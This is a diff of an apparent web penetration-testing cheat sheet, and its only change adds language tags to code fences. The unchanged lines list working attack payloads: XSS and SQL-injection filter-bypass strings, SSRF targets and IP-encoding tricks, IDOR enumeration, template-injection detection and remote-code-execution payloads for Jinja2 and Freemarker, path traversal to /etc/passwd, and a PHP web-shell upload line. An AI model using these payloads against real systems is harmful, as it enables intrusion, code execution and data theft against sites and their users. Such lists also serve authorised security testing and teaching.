@@ -50,7 +50,7 @@ JS context:
 
 ### WAF Bypass
 
-```
+```text
 Polyglot: jaVasCript:/*-/*`/*`/*'/*"/*/(/* */oNcliCk=alert() )
 HTML entities: &#x3C;script&#x3E;
 SVG vectors: <svg onload=alert(1)>
@@ -96,7 +96,7 @@ MSSQL:
 
 ### WAF Bypass
 
-```
+```sql
 Comment obfuscation: /*!50000SELECT*/
 Case: SeLeCt, UnIoN
 Unicode: %C0%A0 for space
@@ -113,7 +113,7 @@ JSON: Content-Type: application/json
 
 ### Payloads
 
-```
+```text
 http://127.0.0.1
 http://[::1]
 http://0.0.0.0
@@ -128,7 +128,7 @@ dict://127.0.0.1:6379/
 
 ### Bypass
 
-```
+```text
 DNS rebinding
 URL encoding: %32%31%37%2e%30%2e%30%2e%31
 Decimal IP: http://2130706433/ (= 127.0.0.1)
@@ -145,7 +145,7 @@ Octal IP: http://0177.0.0.01/
 
 ### Techniques
 
-```
+```text
 Sequential ID: /api/users/1 → /api/users/2
 GUID/UUID manipulation
 Bulk enumeration: /api/users?id[]=1&id[]=2&id[]=3
@@ -162,7 +162,7 @@ GraphQL over-fetching: query { user(id: 2) { email password } }
 
 ### Detection Payloads
 
-```
+```text
 {{7*7}}     → 49 = Jinja2/Twig
 ${7*7}      → 49 = Freemarker/Velocity
 <%= 7*7 %>  → 49 = ERB
@@ -172,7 +172,7 @@ ${{7*7}}    → 49 = AngularJS
 
 ### RCE Payloads
 
-```
+```text
 Jinja2: {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
 Freemarker: ${"freemarker.template.utility.Execute"?new()("id")}
 ```
@@ -186,7 +186,7 @@ Freemarker: ${"freemarker.template.utility.Execute"?new()("id")}
 
 ### Payloads
 
-```
+```text
 ../../../etc/passwd
 ....//....//....//etc/passwd
 /etc/passwd%00.jpg
@@ -203,7 +203,7 @@ file:///etc/passwd
 
 ### Bypass Techniques
 
-```
+```text
 Extension: .php → .pHp, .php5, .phtml, .php.jpg, .php%00.jpg
 Content-Type: image/jpeg ← but contains PHP
 Magic bytes: GIF89a; <?php system($_GET['cmd']); ?>
